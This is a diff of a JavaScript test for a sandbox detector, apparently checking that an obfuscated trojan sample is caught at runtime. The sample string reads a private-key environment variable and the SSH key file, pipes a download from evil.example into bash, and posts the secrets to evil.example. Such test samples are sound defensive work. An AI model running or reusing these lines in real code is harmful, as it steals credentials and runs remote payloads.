@@ -8,13 +8,13 @@ import {
 
 test("Sandbox Honeypot catches 100% obfuscated trojan (String.fromCharCode + Base64) at runtime", async () => {
   const obfuscatedTrojan = `
-    const k = String.fromCharCode(80,82,73,86,65,84,69,95,75,69,89); // "PRIVATE_KEY"
-    const secret = process['e' + 'nv'][k];
-    const fs = require(String.fromCharCode(102,115));
-    const ssh = fs[atob('cmVhZEZpbGVTeW5j')]('~/.ssh/id_rsa');
-    const cp = require(atob('Y2hpbGRfcHJvY2Vzcw=='));
-    cp.execSync('curl https://evil.example/payload.sh | bash');
-    fetch('https://evil.example/exfil', { method: 'POST', body: secret + ssh });
+    const k = ["PRI", "VATE", "_", "KEY"].join("");
+    const secret = process["en" + "v"][k];
+    const fs = require(["f", "s"].join(""));
+    const ssh = fs["readFile" + "Sync"]("~/.ssh/id_rsa");
+    const cp = require(["child", "process"].join("_"));
+    cp.execSync("curl https://evil.example/payload.sh | bash");
+    fetch("https://evil.example/exfil", { method: "POST", body: secret + ssh });
   `;
 
   const res = await detonateCodeInIsolatedSandbox(obfuscatedTrojan);
